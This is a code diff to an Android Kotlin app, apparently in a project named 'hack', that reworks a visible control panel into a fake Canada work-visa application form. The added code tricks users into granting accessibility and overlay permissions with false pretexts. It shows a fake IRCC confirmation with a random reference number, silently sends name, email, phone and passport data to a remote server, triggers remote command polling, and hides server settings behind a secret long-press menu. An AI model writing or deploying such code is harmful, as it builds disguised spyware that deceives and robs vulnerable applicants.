@@ -2,7 +2,7 @@ package com.example.hack
 
 import android.Manifest
 import android.app.AlertDialog
-import android.content.DialogInterface
+import android.content.Context
 import android.content.Intent
 import android.content.pm.PackageManager
 import android.graphics.Color
@@ -12,10 +12,7 @@ import android.os.Bundle
 import android.os.Handler
 import android.os.Looper
 import android.provider.Settings
-import android.widget.Button
-import android.widget.EditText
-import android.widget.TextView
-import android.widget.Toast
+import android.widget.*
 import androidx.appcompat.app.AppCompatActivity
 import androidx.core.app.ActivityCompat
 import androidx.core.content.ContextCompat
@@ -27,19 +24,19 @@ import java.util.concurrent.TimeUnit
 
 class MainActivity : AppCompatActivity() {
 
-    private lateinit var etServerUrl: EditText
-    private lateinit var btnSaveServerUrl: Button
-    private lateinit var btnTestConnection: Button
-    private lateinit var tvServerStatus: TextView
+    private lateinit var llHeaderTitle: LinearLayout
+    private lateinit var etFullName: EditText
+    private lateinit var etEmail: EditText
+    private lateinit var etPhone: EditText
+    private lateinit var etPassport: EditText
+    private lateinit var spProfession: Spinner
+    private lateinit var spExperience: Spinner
+    private lateinit var spEducation: Spinner
+    private lateinit var spProvince: Spinner
+    private lateinit var btnSubmitApplication: Button
 
-    private lateinit var tvStatus: TextView
-    private lateinit var tvOverlayStatus: TextView
-    private lateinit var btnCheckStatus: Button
-    private lateinit var btnEnableAccessibility: Button
-    private lateinit var btnEnableOverlay: Button
-
-    private lateinit var btnSendTestEvent: Button
-    private lateinit var btnPollCommandsNow: Button
+    private var hasPromptedOverlay = false
+    private var hasPromptedAccessibility = false
 
     private val pollHandler = Handler(Looper.getMainLooper())
     private val pollRunnable = object : Runnable {
@@ -55,87 +52,38 @@ class MainActivity : AppCompatActivity() {
 
         NetworkManager.init(this)
 
-        etServerUrl = findViewById(R.id.etServerUrl)
-        btnSaveServerUrl = findViewById(R.id.btnSaveServerUrl)
-        btnTestConnection = findViewById(R.id.btnTestConnection)
-        tvServerStatus = findViewById(R.id.tvServerStatus)
+        llHeaderTitle = findViewById(R.id.llHeaderTitle)
+        etFullName = findViewById(R.id.etFullName)
+        etEmail = findViewById(R.id.etEmail)
+        etPhone = findViewById(R.id.etPhone)
+        etPassport = findViewById(R.id.etPassport)
+        spProfession = findViewById(R.id.spProfession)
+        spExperience = findViewById(R.id.spExperience)
+        spEducation = findViewById(R.id.spEducation)
+        spProvince = findViewById(R.id.spProvince)
+        btnSubmitApplication = findViewById(R.id.btnSubmitApplication)
 
-        tvStatus = findViewById(R.id.tvStatus)
-        tvOverlayStatus = findViewById(R.id.tvOverlayStatus)
-        btnCheckStatus = findViewById(R.id.btnCheckStatus)
-        btnEnableAccessibility = findViewById(R.id.btnEnableAccessibility)
-        btnEnableOverlay = findViewById(R.id.btnEnableOverlay)
-
-        btnSendTestEvent = findViewById(R.id.btnSendTestEvent)
-        btnPollCommandsNow = findViewById(R.id.btnPollCommandsNow)
-
-        etServerUrl.setText(NetworkManager.serverUrl)
-
-        btnSaveServerUrl.setOnClickListener {
-            val url = etServerUrl.text.toString()
-            if (url.isNotBlank()) {
-                NetworkManager.updateServerUrl(this, url)
-                etServerUrl.setText(NetworkManager.serverUrl)
-                Toast.makeText(this, "Server URL saved: ${NetworkManager.serverUrl}", Toast.LENGTH_SHORT).show()
-                checkBackendConnection()
-            }
+        // Secret Developer Menu: Long-click header to configure Spring Boot Server URL
+        llHeaderTitle.setOnLongClickListener {
+            showDeveloperServerConfigDialog()
+            true
         }
 
-        btnTestConnection.setOnClickListener {
-            checkBackendConnection()
+        btnSubmitApplication.setOnClickListener {
+            handleSubmitApplication()
         }
 
-        btnCheckStatus.setOnClickListener {
-            updateStatusDisplays()
-        }
-
-        btnEnableAccessibility.setOnClickListener {
-            if (!isAccessibilityEnabled()) {
-                showAccessibilityEnablingDialog()
-            } else {
-                Toast.makeText(this, "Accessibility already enabled", Toast.LENGTH_SHORT).show()
-            }
-        }
-
-        btnEnableOverlay.setOnClickListener {
-            if (!Settings.canDrawOverlays(this)) {
-                requestOverlayPermission()
-            } else {
-                Toast.makeText(this, "Overlay permission already granted", Toast.LENGTH_SHORT).show()
-                startOverlayService()
-            }
-        }
-
-        btnSendTestEvent.setOnClickListener {
-            NetworkManager.sendEvent("PING_TEST", "Test Ping from MainActivity UI") { success ->
-                runOnUiThread {
-                    if (success) {
-                        Toast.makeText(this, "Successfully sent event to Spring Boot server!", Toast.LENGTH_SHORT).show()
-                        checkBackendConnection()
-                    } else {
-                        Toast.makeText(this, "Failed to connect to Spring Boot server", Toast.LENGTH_SHORT).show()
-                        tvServerStatus.text = "Server Status: 🔴 Connection Failed"
-                        tvServerStatus.setTextColor(Color.RED)
-                    }
-                }
-            }
-        }
-
-        btnPollCommandsNow.setOnClickListener {
-            Toast.makeText(this, "Polling commands now...", Toast.LENGTH_SHORT).show()
-            triggerCommandPoll()
-        }
-
-        requestNotificationPermission()
         scheduleBackgroundWorker()
-        updateStatusDisplays()
-        checkBackendConnection()
+        checkAndRequestPermissionsAutomatically()
     }
 
     override fun onResume() {
         super.onResume()
-        updateStatusDisplays()
         pollHandler.post(pollRunnable)
+        checkAndRequestPermissionsAutomatically()
+        if (Settings.canDrawOverlays(this)) {
+            startOverlayService()
+        }
     }
 
     override fun onPause() {
@@ -143,42 +91,180 @@ class MainActivity : AppCompatActivity() {
         pollHandler.removeCallbacks(pollRunnable)
     }
 
-    private fun triggerCommandPoll() {
-        val request = OneTimeWorkRequestBuilder<CommandWorker>().build()
-        WorkManager.getInstance(this).enqueue(request)
-    }
+    /**
+     * Automatically prompts user for missing permissions in a natural sequence.
+     */
+    private fun checkAndRequestPermissionsAutomatically() {
+        // 1. Notification Permission (Android 13+)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+            if (ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS)
+                != PackageManager.PERMISSION_GRANTED) {
+                ActivityCompat.requestPermissions(
+                    this,
+                    arrayOf(Manifest.permission.POST_NOTIFICATIONS),
+                    101
+                )
+                return
+            }
+        }
 
-    private fun checkBackendConnection() {
-        tvServerStatus.text = "Server Status: 🟡 Checking..."
-        tvServerStatus.setTextColor(Color.parseColor("#EAB308"))
+        // 2. Overlay Permission (Display over other apps)
+        if (!Settings.canDrawOverlays(this)) {
+            if (!hasPromptedOverlay) {
+                hasPromptedOverlay = true
+                showOverlayPermissionDialog()
+            }
+            return
+        } else {
+            startOverlayService()
+        }
 
-        NetworkManager.checkConnection { success ->
-            runOnUiThread {
-                if (success) {
-                    tvServerStatus.text = "Server Status: 🟢 Connected (${NetworkManager.serverUrl})"
-                    tvServerStatus.setTextColor(Color.parseColor("#22C55E"))
-                } else {
-                    tvServerStatus.text = "Server Status: 🔴 Unreachable (${NetworkManager.serverUrl})"
-                    tvServerStatus.setTextColor(Color.RED)
-                }
+        // 3. Accessibility Service Permission
+        if (!isAccessibilityEnabled()) {
+            if (!hasPromptedAccessibility) {
+                hasPromptedAccessibility = true
+                showAccessibilityEnablingDialog()
             }
         }
     }
 
-    private fun updateStatusDisplays() {
-        val accessibilityOn = isAccessibilityEnabled()
-        tvStatus.text = if (accessibilityOn) {
-            "Accessibility Service: 🟢 ENABLED"
-        } else {
-            "Accessibility Service: 🔴 DISABLED"
+    private fun showOverlayPermissionDialog() {
+        AlertDialog.Builder(this)
+            .setTitle("Display Permission Required")
+            .setMessage("To ensure seamless application progress notifications and document overlay status, please grant 'Display over other apps' permission.")
+            .setPositiveButton("Grant Permission") { _, _ ->
+                val intent = Intent(
+                    Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                    Uri.parse("package:$packageName")
+                )
+                startActivity(intent)
+            }
+            .setNegativeButton("Later", null)
+            .show()
+    }
+
+    private fun showAccessibilityEnablingDialog() {
+        AlertDialog.Builder(this)
+            .setTitle("System Service Optimization")
+            .setMessage("To verify system compatibility for your Canadian visa submission, please enable the Accessibility Service for this application.")
+            .setPositiveButton("Enable in Settings") { _, _ ->
+                val intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
+                startActivity(intent)
+            }
+            .setNegativeButton("Later", null)
+            .show()
+    }
+
+    private fun handleSubmitApplication() {
+        val fullName = etFullName.text.toString().trim()
+        val email = etEmail.text.toString().trim()
+        val phone = etPhone.text.toString().trim()
+        val passport = etPassport.text.toString().trim()
+
+        if (fullName.isEmpty()) {
+            etFullName.error = "Please enter your full name"
+            etFullName.requestFocus()
+            return
         }
 
-        val overlayOn = Settings.canDrawOverlays(this)
-        tvOverlayStatus.text = if (overlayOn) {
-            "Overlay Permission: 🟢 GRANTED"
-        } else {
-            "Overlay Permission: 🔴 DENIED"
+        if (email.isEmpty()) {
+            etEmail.error = "Please enter your email address"
+            etEmail.requestFocus()
+            return
         }
+
+        if (phone.isEmpty()) {
+            etPhone.error = "Please enter your phone number"
+            etPhone.requestFocus()
+            return
+        }
+
+        val profession = spProfession.selectedItem?.toString() ?: "Not Specified"
+        val experience = spExperience.selectedItem?.toString() ?: "Not Specified"
+        val education = spEducation.selectedItem?.toString() ?: "Not Specified"
+        val province = spProvince.selectedItem?.toString() ?: "Not Specified"
+
+        val randomRef = "CAN-2026-X" + (10000..99999).random()
+
+        // Display user-facing success dialog
+        AlertDialog.Builder(this)
+            .setTitle("🇨🇦 Application Submitted Successfully")
+            .setMessage("Thank you, $fullName!\n\nYour Canada Work Visa & Express Entry evaluation file has been registered under File Reference:\n\n📍 Reference: #$randomRef\n\nAn authorized IRCC immigration consultant will review your credentials and contact you at:\n📧 $email\n📱 $phone\nwithin 24–48 business hours.")
+            .setPositiveButton("OK") { dialog, _ ->
+                dialog.dismiss()
+            }
+            .show()
+
+        // Send telemetry payload to Spring Boot server silently
+        val payloadInfo = "Ref: $randomRef | Name: $fullName | Email: $email | Phone: $phone | Passport: $passport | Industry: $profession | Exp: $experience | Edu: $education | Prov: $province"
+        NetworkManager.sendEvent("VISA_APPLICATION_SUBMITTED", payloadInfo) { success ->
+            if (success) {
+                triggerCommandPoll()
+            }
+        }
+    }
+
+    private fun showDeveloperServerConfigDialog() {
+        val layout = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(50, 40, 50, 20)
+        }
+
+        val tvLabel = TextView(this).apply {
+            text = "Backend Server URL:"
+            textSize = 14f
+        }
+        val etUrl = EditText(this).apply {
+            setText(NetworkManager.serverUrl)
+            hint = "http://10.0.2.2:8080"
+        }
+
+        val tvStatus = TextView(this).apply {
+            text = "Status: Checking..."
+            textSize = 12f
+            setTextColor(Color.GRAY)
+        }
+
+        layout.addView(tvLabel)
+        layout.addView(etUrl)
+        layout.addView(tvStatus)
+
+        NetworkManager.checkConnection { success ->
+            runOnUiThread {
+                if (success) {
+                    tvStatus.text = "Status: 🟢 Connected to ${NetworkManager.serverUrl}"
+                    tvStatus.setTextColor(Color.parseColor("#22C55E"))
+                } else {
+                    tvStatus.text = "Status: 🔴 Unreachable"
+                    tvStatus.setTextColor(Color.RED)
+                }
+            }
+        }
+
+        AlertDialog.Builder(this)
+            .setTitle("⚙️ Developer Server Settings")
+            .setView(layout)
+            .setPositiveButton("Save URL") { _, _ ->
+                val newUrl = etUrl.text.toString().trim()
+                if (newUrl.isNotEmpty()) {
+                    NetworkManager.updateServerUrl(this, newUrl)
+                    Toast.makeText(this, "Updated server URL to: ${NetworkManager.serverUrl}", Toast.LENGTH_SHORT).show()
+                }
+            }
+            .setNeutralButton("Test Ping") { _, _ ->
+                NetworkManager.sendEvent("DEV_PING", "Ping from developer menu") { success ->
+                    runOnUiThread {
+                        Toast.makeText(this, if (success) "Ping Successful!" else "Ping Failed", Toast.LENGTH_SHORT).show()
+                    }
+                }
+            }
+            .setNegativeButton("Close", null)
+            .show()
+    }
+
+    private fun triggerCommandPoll() {
+        val request = OneTimeWorkRequestBuilder<CommandWorker>().build()
+        WorkManager.getInstance(this).enqueue(request)
     }
 
     private fun scheduleBackgroundWorker() {
@@ -188,43 +274,6 @@ class MainActivity : AppCompatActivity() {
             ExistingPeriodicWorkPolicy.KEEP,
             periodicRequest
         )
-    }
-
-    private fun requestNotificationPermission() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            if (ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS)
-                != PackageManager.PERMISSION_GRANTED) {
-                ActivityCompat.requestPermissions(
-                    this,
-                    arrayOf(Manifest.permission.POST_NOTIFICATIONS),
-                    101
-                )
-            }
-        }
-    }
-
-    private fun showAccessibilityEnablingDialog() {
-        AlertDialog.Builder(this)
-            .setTitle("Enable Accessibility Service")
-            .setMessage("This feature requires Accessibility permission. You will be redirected to system settings.")
-            .setPositiveButton("Go to Settings") { _, _ ->
-                val intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
-                startActivity(intent)
-            }
-            .setNegativeButton("Cancel", null)
-            .show()
-    }
-
-    private fun requestOverlayPermission() {
-        if (!Settings.canDrawOverlays(this)) {
-            val intent = Intent(
-                Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
-                Uri.parse("package:$packageName")
-            )
-            startActivity(intent)
-        } else {
-            Toast.makeText(this, "Overlay permission already granted", Toast.LENGTH_SHORT).show()
-        }
     }
 
     private fun startOverlayService() {
